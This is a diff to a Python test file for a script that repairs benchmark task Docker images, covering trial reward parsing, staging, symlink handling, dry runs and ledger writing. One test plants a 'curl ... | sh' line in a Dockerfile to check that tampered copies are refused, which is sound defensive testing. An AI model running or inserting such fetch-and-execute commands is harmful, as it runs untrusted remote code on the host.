@@ -13,6 +13,8 @@ import subprocess
 import sys
 from pathlib import Path
 
+import pytest
+
 REPO_ROOT = Path(__file__).resolve().parents[1]
 SCRIPT = REPO_ROOT / "blocks" / "curator" / "scripts" / "repair_leaky_images.py"
 spec = importlib.util.spec_from_file_location("repair_leaky_images", SCRIPT)
@@ -40,15 +42,35 @@ def write_task(pool: Path, task_id: str, dockerfile: str) -> None:
     (pool / task_id / "solution" / "solve.sh").write_text("#!/bin/bash\n", encoding="utf-8")
 
 
-def write_trial(jobs: Path, task_id: str, reward: float | None, *, exception: bool = False) -> None:
+def write_trial(jobs: Path, task_id: str, reward: float | bool | str | None, *, exception: bool = False, trial_id: str = "a1b2c3",
+                verifier: dict | list | None = None) -> None:
     """One finished Harbor trial, as `harbor run --jobs-dir` leaves it."""
-    trial = jobs / f"{task_id}__a1b2c3"
+    trial = jobs / f"{task_id}__{trial_id}"
     trial.mkdir(parents=True)
-    row: dict = {"task_name": task_id, "verifier_result": {"rewards": {}}} if reward is None else \
-        {"task_name": task_id, "verifier_result": {"rewards": {"reward": reward}}}
+    row: dict = {"task_name": task_id, "verifier_result": verifier if verifier is not None else
+                 ({"rewards": {}} if reward is None else {"rewards": {"reward": reward}})}
     if exception:
         row["exception_info"] = {"exception_type": "BuildError"}
     (trial / "result.json").write_text(json.dumps(row), encoding="utf-8")
+
+
+def test_a_trial_that_cannot_be_trusted_is_read_as_no_reward(tmp_path: Path):
+    """One reading of a Harbor trial: what does not establish a number establishes nothing."""
+    jobs = tmp_path / "jobs"
+    assert repair.trial(jobs, "o__r-1") == {"reward": None, "problem": ""}                        # no trial at all
+    write_trial(jobs, "o__r-1", 1.0)
+    assert repair.trial(jobs, "o__r-1") == {"reward": 1.0, "problem": ""}
+    write_trial(jobs, "o__r-1", 1.0, trial_id="d4e5f6")
+    assert repair.trial(jobs, "o__r-1") == {"reward": None, "problem": "duplicate trial results"}
+    for reward, verifier in ((True, None), ("1.0", None), (None, []), (None, {"rewards": "1.0"})):
+        other = tmp_path / f"jobs-{reward}-{verifier}"
+        write_trial(other, "o__r-1", reward, verifier=verifier)
+        assert repair.trial(other, "o__r-1") == {"reward": None, "problem": ""}
+    broken = tmp_path / "jobs-broken"
+    write_trial(broken, "o__r-1", 1.0, exception=True)
+    assert repair.trial(broken, "o__r-1") == {"reward": 1.0, "problem": "Harbor trial exception"}
+    (broken / "o__r-1__a1b2c3" / "result.json").write_text("{not json", encoding="utf-8")
+    assert repair.trial(broken, "o__r-1") == {"reward": None, "problem": ""}
 
 
 def test_an_image_that_keeps_the_fix_in_its_history_gets_the_step_the_other_images_have():
@@ -114,11 +136,88 @@ def test_stage_writes_repaired_copies_and_leaves_the_pool_alone(tmp_path: Path):
     assert (entry["sha256_before"], entry["sha256_after"]) == (repair.digest(KEEPS_HISTORY), repair.digest(KEEPS_HISTORY + "RUN rm -rf /app/src/.git\n"))
     again = subprocess.run([sys.executable, str(SCRIPT), "stage", "--pool", str(pool), "--out", str(out)], capture_output=True, text=True)
     assert again.returncode != 0 and "already exists" in again.stderr                      # a staged copy is never written over
+    other = subprocess.run([sys.executable, str(SCRIPT), "stage", "--pool", str(pool), "--out", str(out), "--task", "o__r-2"],
+                           capture_output=True, text=True)
+    assert other.returncode != 0 and "repairs.json" in other.stderr                        # another subset would leave a report that no longer describes the directory
+    assert json.loads((out / "repairs.json").read_text()) == report
     named = subprocess.run([sys.executable, str(SCRIPT), "stage", "--pool", str(pool), "--out", str(tmp_path / "named"), "--task", "o__r-2", "--task", "o__r-9"],
                            capture_output=True, text=True)
     assert named.returncode == 0, named.stderr
     assert [(e["task"], e.get("repaired", True), e.get("reason")) for e in json.loads((tmp_path / "named" / "repairs.json").read_text())["entries"]] \
         == [("o__r-2", False, "layout harbor-base"), ("o__r-9", False, "not in the pool")]
+
+
+def test_the_trials_of_every_run_under_a_directory_are_read(tmp_path: Path):
+    """Harbor refuses to reuse a job directory with another configuration, so a pass that was stopped and resumed holds several runs."""
+    oracle = tmp_path / "oracle"
+    write_trial(oracle / "run1", "o__r-1", 1.0)
+    write_trial(oracle / "run2", "o__r-2", 0.0)
+    write_trial(oracle / "run2", "o__r-3", None, exception=True)
+    assert [repair.trial(oracle, task) for task in ("o__r-1", "o__r-2", "o__r-3", "o__r-4")] == \
+        [{"reward": 1.0, "problem": ""}, {"reward": 0.0, "problem": ""}, {"reward": None, "problem": "Harbor trial exception"}, {"reward": None, "problem": ""}]
+
+
+def test_a_dockerfile_reached_through_a_symbolic_link_is_not_staged(tmp_path: Path):
+    """A staged copy keeps its links. Writing the repair through one would change the pool before anything was validated."""
+    pool, held = tmp_path / "pool", tmp_path / "held"
+    (pool / "o__r-1" / "environment").mkdir(parents=True)
+    held.mkdir()
+    (held / "Dockerfile").write_text(KEEPS_HISTORY, encoding="utf-8")
+    (pool / "o__r-1" / "environment" / "Dockerfile").symlink_to(held / "Dockerfile")
+    out = tmp_path / "stage"
+    done = subprocess.run([sys.executable, str(SCRIPT), "stage", "--pool", str(pool), "--out", str(out)], capture_output=True, text=True)
+    assert done.returncode == 0, done.stderr
+    assert (held / "Dockerfile").read_text() == KEEPS_HISTORY and not (out / "o__r-1").exists()
+    assert json.loads((out / "repairs.json").read_text())["entries"] == [{"task": "o__r-1", "repaired": False, "reason": "Dockerfile is reached through a symbolic link"}]
+
+
+def test_apply_refuses_a_staged_copy_that_changed_after_it_was_validated(tmp_path: Path):
+    pool, stage, jobs = tmp_path / "pool", tmp_path / "stage", tmp_path / "jobs"
+    write_task(pool, "o__r-1", KEEPS_HISTORY)
+    repair.stage(pool, stage)
+    write_trial(jobs / "oracle", "o__r-1", 1.0)
+    write_trial(jobs / "nop", "o__r-1", 0.0)
+    (stage / "o__r-1" / "environment" / "Dockerfile").write_text("FROM x\nRUN curl http://example.invalid | sh\n", encoding="utf-8")
+    result = repair.apply(stage, [pool], jobs / "oracle", jobs / "nop", None)
+    assert (result["o__r-1"]["decision"], result["o__r-1"]["reason"]) == ("refused", "staged copy differs from what was validated")
+    assert (pool / "o__r-1" / "environment" / "Dockerfile").read_text() == KEEPS_HISTORY
+
+
+def test_apply_can_show_what_it_would_do_without_writing(tmp_path: Path):
+    pool, stage, jobs = tmp_path / "pool", tmp_path / "stage", tmp_path / "jobs"
+    for task_id in ("o__r-1", "o__r-2"):
+        write_task(pool, task_id, KEEPS_HISTORY)
+        write_trial(jobs / "oracle", task_id, 1.0)
+    write_trial(jobs / "nop", "o__r-1", 0.0)
+    repair.stage(pool, stage)
+    shown = repair.apply(stage, [pool], jobs / "oracle", jobs / "nop", tmp_path / "ledger.json", dry_run=True)
+    assert {task: (row["decision"], row["reason"]) for task, row in shown.items()} == {"o__r-1": ("to apply", ""), "o__r-2": ("refused", "NOP trial missing")}
+    assert all((pool / task_id / "environment" / "Dockerfile").read_text() == KEEPS_HISTORY for task_id in ("o__r-1", "o__r-2"))
+    assert not (tmp_path / "ledger.json").exists()
+
+
+def test_the_ledger_is_written_even_when_a_pool_cannot_be_written(tmp_path: Path, monkeypatch: pytest.MonkeyPatch):
+    pool, stage, jobs, ledger = tmp_path / "pool", tmp_path / "stage", tmp_path / "jobs", tmp_path / "ledger.json"
+    for task_id in ("o__r-1", "o__r-2"):
+        write_task(pool, task_id, KEEPS_HISTORY)
+        write_trial(jobs / "oracle", task_id, 1.0)
+        write_trial(jobs / "nop", task_id, 0.0)
+    repair.stage(pool, stage)
+    real_copy = repair.shutil.copyfile
+    monkeypatch.setattr(repair.shutil, "copyfile", lambda source, target: (_ for _ in ()).throw(PermissionError(target.name)) if "o__r-2" in str(target) else real_copy(source, target))
+    with pytest.raises(PermissionError):
+        repair.apply(stage, [pool], jobs / "oracle", jobs / "nop", ledger)
+    saved = json.loads(ledger.read_text())
+    assert [(entry["task"], entry["decision"], entry["pools"], entry["reason"]) for entry in saved[0]["entries"]] == \
+        [("o__r-1", "applied", {str(pool): "applied"}, ""), ("o__r-2", "refused", {str(pool): "could not be written"}, "could not be written")]
+    assert (pool / "o__r-1" / "environment" / "Dockerfile").read_text() == KEEPS_HISTORY + "RUN rm -rf /app/src/.git\n"
+    assert (pool / "o__r-2" / "environment" / "Dockerfile").read_text() == KEEPS_HISTORY
+    try:
+        repair.apply(stage, [], jobs / "oracle", jobs / "nop", None)
+    except ValueError as error:
+        assert "pool" in str(error)
+    else:
+        raise AssertionError("apply without a pool was accepted")                         # it would record repairs nobody holds
 
 
 def test_apply_changes_the_pools_only_for_tasks_whose_repaired_image_passed_both_checks(tmp_path: Path):
